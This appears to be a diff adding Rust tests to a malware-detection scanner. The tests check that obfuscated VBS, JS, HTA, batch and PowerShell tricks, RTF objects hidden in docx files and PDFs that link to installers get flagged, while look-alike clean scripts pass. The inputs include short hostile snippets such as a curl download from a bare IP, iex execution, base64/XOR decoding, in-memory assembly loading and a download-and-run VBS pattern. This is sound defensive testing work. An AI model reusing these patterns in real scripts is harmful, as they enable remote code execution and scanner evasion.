@@ -1843,6 +1843,23 @@ fn rtf_chunk_inside_docx_is_checked() {
     let docx = z.finish().unwrap().into_inner();
     let f: Vec<String> = engine::check_bytes(&docx, "invoice.docx", &s, &mut sc).into_iter().map(|f| f.name).collect();
     assert!(f.iter().any(|n| n.contains("RTF object data is obfuscated")), "{f:?}");
+    // the same RTF renamed to .xml
+    let mut z = zip::ZipWriter::new(std::io::Cursor::new(vec![]));
+    z.start_file("word/tition.xml", zip::write::SimpleFileOptions::default()).unwrap();
+    z.write_all(rtf).unwrap();
+    let docx = z.finish().unwrap().into_inner();
+    let f: Vec<String> = engine::check_bytes(&docx, "invoice.docx", &s, &mut sc).into_iter().map(|f| f.name).collect();
+    assert!(f.iter().any(|n| n.contains("RTF object data is obfuscated")), "{f:?}");
+}
+
+#[test]
+fn short_pdf_that_links_to_a_program() {
+    let hit = |url: &str, pages: usize| {
+        let pdf = format!("%PDF-1.4\n{}<</S/URI/URI(https://files.example/{url})>>", "<</Type/Page /Font 1>>\n".repeat(pages));
+        crate::docs::check_pdf(pdf.as_bytes(), &crate::docs::pdf_parts(pdf.as_bytes())).iter().any(|h| h.contains("links straight"))
+    };
+    assert!(hit("setup.exe", 1) && hit("a/lnstaller.msi?x=1", 2));
+    assert!(!hit("setup.exe", 30) && !hit("about", 1) && !hit("an.exemption", 1));
 }
 
 #[test]
@@ -2127,6 +2144,60 @@ fn upx_matches_the_real_tool() {
     }
     assert!(relocs > 0);
     assert_eq!(bad, 0);
+}
+
+/// What the newest samples of Dec 2026 slipped past, and normal scripts that look alike.
+#[test]
+fn december_2026_script_tricks_are_flagged() {
+    use crate::script::{check, tricks};
+    let has = |v: Vec<String>, k: &str| v.iter().any(|h| h.contains(k));
+    let sums = format!("x = Array({}0)", "(1806-1747),(-5444+5583),".repeat(60));
+    let blob = format!("$a='H4sI{}';", "Ab3".repeat(600));
+    let typed = format!("@echo off\n{}", format!("echo {}\n", "Qk9".repeat(30)).repeat(60));
+    let dims: String = (0..20).map(|i| format!("Dim qFirstHeader{}\n", 1000 + i)).collect();
+    let numbers = format!("{}new ActiveXObject(n);", "d += \"77,90,144,\";\n".repeat(60));
+    let xors = "$a = $b -bxor 7\n".repeat(100);
+    for (text, ext, want) in [
+        (sums.as_str(), ".vbs", "Machine-obfuscated"),
+        (dims.as_str(), ".vbs", "Machine-obfuscated"),
+        ("while(!![]){var k=-parseInt(S(0x1))/0x1;}", ".hta", "Machine-obfuscated"),
+        ("if %~z0 lss 1655426 exit /b", ".bat", "Machine-obfuscated"),
+        (blob.as_str(), ".ps1", "decodes"),
+        ("f=new ActiveXObject(names[1]); f.ExpandEnvironmentStrings(q)", ".js", "decodes"),
+        (typed.as_str(), ".bat", "base64"),
+        ("curl -o a.gz http://8.8.4.4/a.gz", ".bat", "only a number"),
+        ("var a=new ActiveXObject(q([12,34],5,6)); a.ExpandEnvironmentStrings(b)", ".js", "decodes"),
+        (numbers.as_str(), ".js", "decodes"),
+        (xors.as_str(), ".ps1", "Machine-obfuscated"),
+        ("@EcHo oFf\nsEt a=1\ngOTo b\neCHo x\nsTaRT y", ".bat", "Machine-obfuscated"),
+        ("<script>new ActiveXObject('WScript.Shell');CreateObject(x).Run(y);window.close()</script>", ".hta", "closes its window"),
+        ("MSXML2.XMLHTTP\nADODB.Stream\ns.SaveToFile p\nsh.Run p", ".vbs", "Downloads and runs"),
+    ] {
+        assert!(has(tricks(text.as_bytes(), ext), want), "{ext} {want}");
+    }
+    assert!(has(tricks(b"o=o&Chr(CLng(\"&H\"&Mid(a,i,2)) Xor Asc(Mid(k,j,1)))", ".vbs"), "decodes"));
+    assert!(has(check(b"$r=(iex $d 2>&1|Out-String)"), "another computer"));
+    assert!(has(check(b"$k=[Convert]::FromBase64String($s)|%{$_ -bxor 7}"), "decodes"));
+    assert!(has(check(b"&(gcm i*x)"), "wildcard"));
+    assert!(has(check(b"[Reflection.Assembly]::'Load'($d)"), "into memory"));
+    let numbered = |word: &dyn Fn(u8) -> String| (0..60u8).map(|i| format!("{}{}\0", word(i), 100 + i as u32)).collect::<String>();
+    let letters = |i: u8| format!("Consumer{}{}", (b'A' + i % 26) as char, "x".repeat(1 + i as usize / 26));
+    assert_eq!(engine::crypter_names(numbered(&letters).as_bytes()), 60);
+    assert_eq!(engine::crypter_names(numbered(&|_| "HttpError".into()).as_bytes()), 1);
+    let index = format!("Search.setIndex({{\"expandenvironmentstrings\":[{}]}})", "1,".repeat(60_000)); // Python's own documentation
+    for (text, ext) in [
+        ("curl http://192.168.1.10/a.zip -o a.zip\ncurl http://127.0.0.1:8080/", ".bat"),
+        ("for(i=0;i<v.length;i++)new ActiveXObject(v[i]);", ".js"),
+        ("Write-Host 'v1 (10-2)'; Get-Command -Name git", ".ps1"),
+        ("while(!![]){parseInt('1')}", ".js"), // a web page's
+        ("echo building\necho done", ".cmd"),
+        (index.as_str(), ".js"),
+        ("@Echo Off\nSet a=1\nSET b=2\nEcho x\nGoto c\nCall d\nStart e\nSetLocal", ".cmd"),
+        ("v += \"1,2\"; new ActiveXObject('Msxml2.XMLHTTP');", ".js"),
+        ("urlopen('http://8.8.4.4/') webclient", ".pyc"),
+    ] {
+        assert!(tricks(text.as_bytes(), ext).is_empty() && check(text.as_bytes()).is_empty(), "{text}");
+    }
 }
 
 /// Model training input: features of the clean programs under SPINY_SCAN (folders separated by ';').
